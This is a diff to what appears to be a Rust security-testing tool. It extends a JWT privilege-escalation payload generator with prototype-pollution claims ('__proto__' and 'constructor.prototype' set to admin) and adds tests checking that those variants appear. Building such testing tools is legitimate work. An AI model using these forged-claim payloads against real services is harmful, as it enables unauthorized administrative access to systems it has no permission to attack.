@@ -1487,6 +1487,11 @@ pub fn generate_claims_privesc_payload(token: &str) -> Result<Vec<String>> {
         ("permissions", json!(["*"])),
         ("user_type", json!("admin")),
         ("userType", json!("admin")),
+        ("__proto__", json!({ "admin": true, "isAdmin": true })),
+        (
+            "constructor",
+            json!({ "prototype": { "admin": true, "isAdmin": true } }),
+        ),
     ];
 
     let mut payloads = Vec::with_capacity(escalations.len());
@@ -3525,6 +3530,21 @@ mod tests {
                 && v.get("sub").and_then(|s| s.as_str()) == Some("1234567890")
         });
         assert!(found, "expected role=admin variant preserving original sub");
+        assert!(payloads.iter().any(|payload| {
+            decode_claims(payload)
+                .get("__proto__")
+                .and_then(|value| value.get("admin"))
+                .and_then(Value::as_bool)
+                == Some(true)
+        }));
+        assert!(payloads.iter().any(|payload| {
+            decode_claims(payload)
+                .get("constructor")
+                .and_then(|value| value.get("prototype"))
+                .and_then(|value| value.get("isAdmin"))
+                .and_then(Value::as_bool)
+                == Some(true)
+        }));
     }
 
     #[test]
